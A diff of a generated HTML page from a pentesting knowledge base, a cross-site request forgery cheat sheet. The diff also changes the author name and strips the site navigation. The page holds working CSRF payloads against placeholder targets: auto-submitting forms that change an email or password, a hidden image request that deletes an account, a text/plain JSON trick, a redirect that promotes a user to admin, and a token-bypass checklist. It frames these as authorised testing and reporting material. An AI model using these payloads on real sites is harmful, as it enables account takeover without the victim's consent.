@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:23 -->
+<!-- 2026-08-07 Fri 15:47 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Cross-Site Request Forgery</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,20 +868,20 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgd945ade">1. Identifying CSRF Candidates</a></li>
-<li><a href="#org8c3c2ac">2. Basic CSRF Payloads</a>
+<li><a href="#org0faf770">1. Identifying CSRF Candidates</a></li>
+<li><a href="#org4b896dc">2. Basic CSRF Payloads</a>
 <ul>
-<li><a href="#orgbb081f8">POST Form — Auto-Submit</a></li>
-<li><a href="#org72dc077">GET Request — Image Tag</a></li>
-<li><a href="#orga3d032d">JSON POST — Content-Type Caveat</a></li>
+<li><a href="#org72c4a98">POST Form — Auto-Submit</a></li>
+<li><a href="#org25bac0e">GET Request — Image Tag</a></li>
+<li><a href="#org38cf376">JSON POST — Content-Type Caveat</a></li>
 </ul>
 </li>
-<li><a href="#org5a44857">3. CSRF Token Bypass Techniques</a></li>
-<li><a href="#org2b3cc9b">4. SameSite Cookie Bypass</a></li>
-<li><a href="#org1b8f97e">5. Proof of Concept Page</a></li>
-<li><a href="#org341ed1e">6. Burp Suite — Generate CSRF PoC</a></li>
-<li><a href="#orgb7f0fb3">7. Reporting Template</a></li>
-<li><a href="#orgb956871">Tips</a></li>
+<li><a href="#orgb19ae1b">3. CSRF Token Bypass Techniques</a></li>
+<li><a href="#org5f452fd">4. SameSite Cookie Bypass</a></li>
+<li><a href="#orgeabf176">5. Proof of Concept Page</a></li>
+<li><a href="#org333ce9d">6. Burp Suite — Generate CSRF PoC</a></li>
+<li><a href="#org4bbea59">7. Reporting Template</a></li>
+<li><a href="#orgac7172b">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -924,15 +906,15 @@ Related: <a href="20260207T065314--cross-site-scripting__cybersecurity_technique
          <a href="20260611T064753--web-application-testing-methodology__cybersecurity_pentesting_technique.html">Web Application Testing Methodology</a>
          <a href="20260614T002010--pt1-vulnerability-classification-cheat-sheet__comparison_cybersecurity_pentesting_reference.html">PT1 Vulnerability Classification Cheat Sheet</a>
 </p>
-<div id="outline-container-orgd945ade" class="outline-2">
-<h2 id="orgd945ade">1. Identifying CSRF Candidates</h2>
-<div class="outline-text-2" id="text-orgd945ade">
+<div id="outline-container-org0faf770" class="outline-2">
+<h2 id="org0faf770">1. Identifying CSRF Candidates</h2>
+<div class="outline-text-2" id="text-org0faf770">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_49037047b4344f5db4642636d4229ddf>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_3804640b6d954bd0a494dc0a0f7abff6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_49037047b4344f5db4642636d4229ddf=document.querySelector('button[name=btn_49037047b4344f5db4642636d4229ddf]');
-copyBtnbtn_49037047b4344f5db4642636d4229ddf.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`Look for state-changing actions without CSRF protection:\n- Password / email change\n- Account deletion\n- Fund transfer / order placement\n- Admin actions (user creation, privilege changes)\n- Settings updates\n\nSigns of CSRF token absence:\n- No hidden token field in forms\n- No X-CSRF-Token / X-Requested-With header in requests\n- Token present but not validated (same token works repeatedly)\n- Token present but not tied to session (any valid token accepted)\n`);copyBtnbtn_49037047b4344f5db4642636d4229ddf.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_49037047b4344f5db4642636d4229ddf.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3804640b6d954bd0a494dc0a0f7abff6=document.querySelector('button[name=btn_3804640b6d954bd0a494dc0a0f7abff6]');
+copyBtnbtn_3804640b6d954bd0a494dc0a0f7abff6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`Look for state-changing actions without CSRF protection:\n- Password / email change\n- Account deletion\n- Fund transfer / order placement\n- Admin actions (user creation, privilege changes)\n- Settings updates\n\nSigns of CSRF token absence:\n- No hidden token field in forms\n- No X-CSRF-Token / X-Requested-With header in requests\n- Token present but not validated (same token works repeatedly)\n- Token present but not tied to session (any valid token accepted)\n`);copyBtnbtn_3804640b6d954bd0a494dc0a0f7abff6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3804640b6d954bd0a494dc0a0f7abff6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -958,19 +940,19 @@ action still succeeds, CSRF protection is absent or broken.
 </p>
 </div>
 </div>
-<div id="outline-container-org8c3c2ac" class="outline-2">
-<h2 id="org8c3c2ac">2. Basic CSRF Payloads</h2>
-<div class="outline-text-2" id="text-org8c3c2ac">
+<div id="outline-container-org4b896dc" class="outline-2">
+<h2 id="org4b896dc">2. Basic CSRF Payloads</h2>
+<div class="outline-text-2" id="text-org4b896dc">
 </div>
-<div id="outline-container-orgbb081f8" class="outline-3">
-<h3 id="orgbb081f8">POST Form — Auto-Submit</h3>
-<div class="outline-text-3" id="text-orgbb081f8">
+<div id="outline-container-org72c4a98" class="outline-3">
+<h3 id="org72c4a98">POST Form — Auto-Submit</h3>
+<div class="outline-text-3" id="text-org72c4a98">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_8ab99078a7ee4ad294f27e753e344a37>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_037fed499d264d8a8e6378566fc1b9e0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8ab99078a7ee4ad294f27e753e344a37=document.querySelector('button[name=btn_8ab99078a7ee4ad294f27e753e344a37]');
-copyBtnbtn_8ab99078a7ee4ad294f27e753e344a37.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"https://target.com/account/change-email\"\n          method=\"POST\">\n      <input type=\"hidden\" name=\"email\" value=\"attacker@evil.com\">\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>\n`);copyBtnbtn_8ab99078a7ee4ad294f27e753e344a37.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8ab99078a7ee4ad294f27e753e344a37.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_037fed499d264d8a8e6378566fc1b9e0=document.querySelector('button[name=btn_037fed499d264d8a8e6378566fc1b9e0]');
+copyBtnbtn_037fed499d264d8a8e6378566fc1b9e0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"https://target.com/account/change-email\"\n          method=\"POST\">\n      <input type=\"hidden\" name=\"email\" value=\"attacker@evil.com\">\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>\n`);copyBtnbtn_037fed499d264d8a8e6378566fc1b9e0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_037fed499d264d8a8e6378566fc1b9e0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -987,15 +969,15 @@ let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"
 </div></div>
 </div>
 </div>
-<div id="outline-container-org72dc077" class="outline-3">
-<h3 id="org72dc077">GET Request — Image Tag</h3>
-<div class="outline-text-3" id="text-org72dc077">
+<div id="outline-container-org25bac0e" class="outline-3">
+<h3 id="org25bac0e">GET Request — Image Tag</h3>
+<div class="outline-text-3" id="text-org25bac0e">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_a12e0d89d6ed48378eb30e96fb6bcf5a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_08632246e7b64acba074896ca14cf9e8>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a12e0d89d6ed48378eb30e96fb6bcf5a=document.querySelector('button[name=btn_a12e0d89d6ed48378eb30e96fb6bcf5a]');
-copyBtnbtn_a12e0d89d6ed48378eb30e96fb6bcf5a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!-- State-changing GET is exploitable without form -->\n<img src=\"https://target.com/account/delete?confirm=true\"\n     style=\"display:none\">\n`);copyBtnbtn_a12e0d89d6ed48378eb30e96fb6bcf5a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a12e0d89d6ed48378eb30e96fb6bcf5a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_08632246e7b64acba074896ca14cf9e8=document.querySelector('button[name=btn_08632246e7b64acba074896ca14cf9e8]');
+copyBtnbtn_08632246e7b64acba074896ca14cf9e8.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!-- State-changing GET is exploitable without form -->\n<img src=\"https://target.com/account/delete?confirm=true\"\n     style=\"display:none\">\n`);copyBtnbtn_08632246e7b64acba074896ca14cf9e8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_08632246e7b64acba074896ca14cf9e8.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1006,9 +988,9 @@ let res = copyTextToClipboard(`<!-- State-changing GET is exploitable without fo
 </div></div>
 </div>
 </div>
-<div id="outline-container-orga3d032d" class="outline-3">
-<h3 id="orga3d032d">JSON POST — Content-Type Caveat</h3>
-<div class="outline-text-3" id="text-orga3d032d">
+<div id="outline-container-org38cf376" class="outline-3">
+<h3 id="org38cf376">JSON POST — Content-Type Caveat</h3>
+<div class="outline-text-3" id="text-org38cf376">
 <p>
 Standard CSRF only works with <code>application/x-www-form-urlencoded</code>,
 <code>multipart/form-data</code>, or <code>text/plain</code> content types. JSON APIs
@@ -1021,11 +1003,11 @@ Exception: if the server accepts <code>text/plain</code> with JSON body:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_44931780e0c949b196b673c6b51e514d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_2802efa4fa8f4154b17636fc2ea666c1>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_44931780e0c949b196b673c6b51e514d=document.querySelector('button[name=btn_44931780e0c949b196b673c6b51e514d]');
-copyBtnbtn_44931780e0c949b196b673c6b51e514d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"https://target.com/api/settings\"\n          method=\"POST\" enctype=\"text/plain\">\n      <!-- name=value becomes the POST body -->\n      <!-- Craft so that value parses as valid JSON -->\n      <input type=\"hidden\" name='{\"email\":\"attacker@evil.com\",\"x\"' value='\"}'>\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>\n`);copyBtnbtn_44931780e0c949b196b673c6b51e514d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_44931780e0c949b196b673c6b51e514d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_2802efa4fa8f4154b17636fc2ea666c1=document.querySelector('button[name=btn_2802efa4fa8f4154b17636fc2ea666c1]');
+copyBtnbtn_2802efa4fa8f4154b17636fc2ea666c1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"https://target.com/api/settings\"\n          method=\"POST\" enctype=\"text/plain\">\n      <!-- name=value becomes the POST body -->\n      <!-- Craft so that value parses as valid JSON -->\n      <input type=\"hidden\" name='{\"email\":\"attacker@evil.com\",\"x\"' value='\"}'>\n    </form>\n    <script>document.getElementById('csrf').submit();</script>\n  </body>\n</html>\n`);copyBtnbtn_2802efa4fa8f4154b17636fc2ea666c1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2802efa4fa8f4154b17636fc2ea666c1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1045,20 +1027,20 @@ let res = copyTextToClipboard(`<html>\n  <body>\n    <form id=\"csrf\" action=\"
 </div>
 </div>
 </div>
-<div id="outline-container-org5a44857" class="outline-2">
-<h2 id="org5a44857">3. CSRF Token Bypass Techniques</h2>
-<div class="outline-text-2" id="text-org5a44857">
+<div id="outline-container-orgb19ae1b" class="outline-2">
+<h2 id="orgb19ae1b">3. CSRF Token Bypass Techniques</h2>
+<div class="outline-text-2" id="text-orgb19ae1b">
 <p>
 When a token is present, test each bypass before concluding it
 is properly protected:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_8998bc7d10d64b09baf71edcbd3ba475>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_f266c8718aca43db95d12df9dc6876c9>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8998bc7d10d64b09baf71edcbd3ba475=document.querySelector('button[name=btn_8998bc7d10d64b09baf71edcbd3ba475]');
-copyBtnbtn_8998bc7d10d64b09baf71edcbd3ba475.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1. Remove the token entirely — if action succeeds, token not validated\n2. Use an empty token value — token= or token=null\n3. Use another user's valid token — if accepted, token not tied to session\n4. Change request method — if POST is protected, try GET with same params\n5. Change Content-Type — if JSON is checked, try form-encoded\n6. Remove the token parameter entirely (not just blank the value)\n`);copyBtnbtn_8998bc7d10d64b09baf71edcbd3ba475.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8998bc7d10d64b09baf71edcbd3ba475.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_f266c8718aca43db95d12df9dc6876c9=document.querySelector('button[name=btn_f266c8718aca43db95d12df9dc6876c9]');
+copyBtnbtn_f266c8718aca43db95d12df9dc6876c9.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1. Remove the token entirely — if action succeeds, token not validated\n2. Use an empty token value — token= or token=null\n3. Use another user's valid token — if accepted, token not tied to session\n4. Change request method — if POST is protected, try GET with same params\n5. Change Content-Type — if JSON is checked, try form-encoded\n6. Remove the token parameter entirely (not just blank the value)\n`);copyBtnbtn_f266c8718aca43db95d12df9dc6876c9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f266c8718aca43db95d12df9dc6876c9.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1072,11 +1054,11 @@ let res = copyTextToClipboard(`1. Remove the token entirely — if action succee
 </div></div>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9286582363e447f1b1aa9490bf0d27f7>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_6ffa32b1b8f8469daafd07e33724b51f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9286582363e447f1b1aa9490bf0d27f7=document.querySelector('button[name=btn_9286582363e447f1b1aa9490bf0d27f7]');
-copyBtnbtn_9286582363e447f1b1aa9490bf0d27f7.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# In Burp Repeater — test each:\n# Original: POST /change-email  token=abc123&email=new@email.com\n# Test 1:   POST /change-email  email=new@email.com\n# Test 2:   POST /change-email  token=&email=new@email.com\n# Test 3:   POST /change-email  token=OTHER_USER_TOKEN&email=new@email.com\n# Test 4:   GET  /change-email?token=abc123&email=new@email.com\n`);copyBtnbtn_9286582363e447f1b1aa9490bf0d27f7.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9286582363e447f1b1aa9490bf0d27f7.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_6ffa32b1b8f8469daafd07e33724b51f=document.querySelector('button[name=btn_6ffa32b1b8f8469daafd07e33724b51f]');
+copyBtnbtn_6ffa32b1b8f8469daafd07e33724b51f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# In Burp Repeater — test each:\n# Original: POST /change-email  token=abc123&email=new@email.com\n# Test 1:   POST /change-email  email=new@email.com\n# Test 2:   POST /change-email  token=&email=new@email.com\n# Test 3:   POST /change-email  token=OTHER_USER_TOKEN&email=new@email.com\n# Test 4:   GET  /change-email?token=abc123&email=new@email.com\n`);copyBtnbtn_6ffa32b1b8f8469daafd07e33724b51f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_6ffa32b1b8f8469daafd07e33724b51f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1090,9 +1072,9 @@ let res = copyTextToClipboard(`# In Burp Repeater — test each:\n# Original: PO
 </div></div>
 </div>
 </div>
-<div id="outline-container-org2b3cc9b" class="outline-2">
-<h2 id="org2b3cc9b">4. SameSite Cookie Bypass</h2>
-<div class="outline-text-2" id="text-org2b3cc9b">
+<div id="outline-container-org5f452fd" class="outline-2">
+<h2 id="org5f452fd">4. SameSite Cookie Bypass</h2>
+<div class="outline-text-2" id="text-org5f452fd">
 <p>
 Modern browsers default <code>SameSite=Lax</code> which blocks cross-site
 POST but permits top-level GET navigation. Test accordingly:
@@ -1143,11 +1125,11 @@ POST but permits top-level GET navigation. Test accordingly:
 </table>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_5db5af9d045e4484b592e87528c239f3>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_78508d923fcb4992871e444907437326>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_5db5af9d045e4484b592e87528c239f3=document.querySelector('button[name=btn_5db5af9d045e4484b592e87528c239f3]');
-copyBtnbtn_5db5af9d045e4484b592e87528c239f3.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!-- SameSite=Lax bypass — top-level GET navigation -->\n<!-- Works if the state-changing action accepts GET -->\n<a href=\"https://target.com/promote?user=attacker&role=admin\">Click here</a>\n\n<!-- Or redirect automatically -->\n<script>\n  window.location = \"https://target.com/promote?user=attacker&role=admin\";\n</script>\n`);copyBtnbtn_5db5af9d045e4484b592e87528c239f3.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5db5af9d045e4484b592e87528c239f3.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_78508d923fcb4992871e444907437326=document.querySelector('button[name=btn_78508d923fcb4992871e444907437326]');
+copyBtnbtn_78508d923fcb4992871e444907437326.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!-- SameSite=Lax bypass — top-level GET navigation -->\n<!-- Works if the state-changing action accepts GET -->\n<a href=\"https://target.com/promote?user=attacker&role=admin\">Click here</a>\n\n<!-- Or redirect automatically -->\n<script>\n  window.location = \"https://target.com/promote?user=attacker&role=admin\";\n</script>\n`);copyBtnbtn_78508d923fcb4992871e444907437326.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_78508d923fcb4992871e444907437326.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1163,20 +1145,20 @@ let res = copyTextToClipboard(`<!-- SameSite=Lax bypass — top-level GET naviga
 </div></div>
 </div>
 </div>
-<div id="outline-container-org1b8f97e" class="outline-2">
-<h2 id="org1b8f97e">5. Proof of Concept Page</h2>
-<div class="outline-text-2" id="text-org1b8f97e">
+<div id="outline-container-orgeabf176" class="outline-2">
+<h2 id="orgeabf176">5. Proof of Concept Page</h2>
+<div class="outline-text-2" id="text-orgeabf176">
 <p>
 Host this on your attacker server and send the URL to the victim
 (or demonstrate by visiting it yourself while authenticated):
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_dbe0e2c156f34a03954e8a918d2bd27c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTML</span><button class='copyBtn' name=btn_e765055390bb4abc98e2ddfe456b1b6b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_dbe0e2c156f34a03954e8a918d2bd27c=document.querySelector('button[name=btn_dbe0e2c156f34a03954e8a918d2bd27c]');
-copyBtnbtn_dbe0e2c156f34a03954e8a918d2bd27c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`<!DOCTYPE html>\n<html>\n<head><title>CSRF PoC</title></head>\n<body onload=\"document.getElementById('csrf').submit()\">\n  <h1>Page Loading...</h1>\n  <form id=\"csrf\"\n        action=\"https://TARGET/account/change-password\"\n        method=\"POST\"\n        style=\"display:none\">\n    <input type=\"hidden\" name=\"new_password\" value=\"Pwned123!\">\n    <input type=\"hidden\" name=\"confirm_password\" value=\"Pwned123!\">\n  </form>\n</body>\n</html>\n`);copyBtnbtn_dbe0e2c156f34a03954e8a918d2bd27c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dbe0e2c156f34a03954e8a918d2bd27c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e765055390bb4abc98e2ddfe456b1b6b=document.querySelector('button[name=btn_e765055390bb4abc98e2ddfe456b1b6b]');
+copyBtnbtn_e765055390bb4abc98e2ddfe456b1b6b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`<!DOCTYPE html>\n<html>\n<head><title>CSRF PoC</title></head>\n<body onload=\"document.getElementById('csrf').submit()\">\n  <h1>Page Loading...</h1>\n  <form id=\"csrf\"\n        action=\"https://TARGET/account/change-password\"\n        method=\"POST\"\n        style=\"display:none\">\n    <input type=\"hidden\" name=\"new_password\" value=\"Pwned123!\">\n    <input type=\"hidden\" name=\"confirm_password\" value=\"Pwned123!\">\n  </form>\n</body>\n</html>\n`);copyBtnbtn_e765055390bb4abc98e2ddfe456b1b6b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e765055390bb4abc98e2ddfe456b1b6b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1198,11 +1180,11 @@ let res = copyTextToClipboard(`<!DOCTYPE html>\n<html>\n<head><title>CSRF PoC</t
 </div></div>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e412fa350ca9461ba19950a57f30eae6>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_878c543a011a4facac9942ad5f0a4ac9>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e412fa350ca9461ba19950a57f30eae6=document.querySelector('button[name=btn_e412fa350ca9461ba19950a57f30eae6]');
-copyBtnbtn_e412fa350ca9461ba19950a57f30eae6.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Serve from attacker machine\npython3 -m http.server 8080\n# Visit http://$ATTACKER:8080/csrf.html while authenticated on target\n`);copyBtnbtn_e412fa350ca9461ba19950a57f30eae6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e412fa350ca9461ba19950a57f30eae6.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9=document.querySelector('button[name=btn_878c543a011a4facac9942ad5f0a4ac9]');
+copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Serve from attacker machine\npython3 -m http.server 8080\n# Visit http://$ATTACKER:8080/csrf.html while authenticated on target\n`);copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_878c543a011a4facac9942ad5f0a4ac9.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1213,19 +1195,19 @@ let res = copyTextToClipboard(`# Serve from attacker machine\npython3 -m http.se
 </div></div>
 </div>
 </div>
-<div id="outline-container-org341ed1e" class="outline-2">
-<h2 id="org341ed1e">6. Burp Suite — Generate CSRF PoC</h2>
-<div class="outline-text-2" id="text-org341ed1e">
+<div id="outline-container-org333ce9d" class="outline-2">
+<h2 id="org333ce9d">6. Burp Suite — Generate CSRF PoC</h2>
+<div class="outline-text-2" id="text-org333ce9d">
 <p>
 Burp can generate the PoC HTML automatically:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_0d3b9ef2f0964d50bfbc283e148f030c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_3a276a73725844adb638de4a95e1fede>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0d3b9ef2f0964d50bfbc283e148f030c=document.querySelector('button[name=btn_0d3b9ef2f0964d50bfbc283e148f030c]');
-copyBtnbtn_0d3b9ef2f0964d50bfbc283e148f030c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1. Intercept the state-changing request in Proxy\n2. Right-click → Engagement tools → Generate CSRF PoC\n3. Copy the generated HTML\n4. Test in browser while authenticated to target\n`);copyBtnbtn_0d3b9ef2f0964d50bfbc283e148f030c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0d3b9ef2f0964d50bfbc283e148f030c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3a276a73725844adb638de4a95e1fede=document.querySelector('button[name=btn_3a276a73725844adb638de4a95e1fede]');
+copyBtnbtn_3a276a73725844adb638de4a95e1fede.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1. Intercept the state-changing request in Proxy\n2. Right-click → Engagement tools → Generate CSRF PoC\n3. Copy the generated HTML\n4. Test in browser while authenticated to target\n`);copyBtnbtn_3a276a73725844adb638de4a95e1fede.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3a276a73725844adb638de4a95e1fede.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1237,9 +1219,9 @@ let res = copyTextToClipboard(`1. Intercept the state-changing request in Proxy\
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgb7f0fb3" class="outline-2">
-<h2 id="orgb7f0fb3">7. Reporting Template</h2>
-<div class="outline-text-2" id="text-orgb7f0fb3">
+<div id="outline-container-org4bbea59" class="outline-2">
+<h2 id="org4bbea59">7. Reporting Template</h2>
+<div class="outline-text-2" id="text-org4bbea59">
 <p>
 <b>Classification:</b> Cross-Site Request Forgery (CSRF)
 </p>
@@ -1261,7 +1243,7 @@ their knowledge or consent.
 <p>
 <b>Evidence:</b>
 </p>
-<pre class="example" id="org37b249d">
+<pre class="example" id="orgdcefc8d">
 # Forged request succeeds without token
 POST /account/change-email HTTP/1.1
 Host: target.com
@@ -1285,9 +1267,9 @@ HTTP/1.1 200 OK
 </ul>
 </div>
 </div>
-<div id="outline-container-orgb956871" class="outline-2">
-<h2 id="orgb956871">Tips</h2>
-<div class="outline-text-2" id="text-orgb956871">
+<div id="outline-container-orgac7172b" class="outline-2">
+<h2 id="orgac7172b">Tips</h2>
+<div class="outline-text-2" id="text-orgac7172b">
 <ul class="org-ul">
 <li>Always check whether tokens are validated server-side, not just
 present — remove the token entirely as the first test</li>
@@ -1305,20 +1287,6 @@ request without the token, classify as CSRF</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1326,7 +1294,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
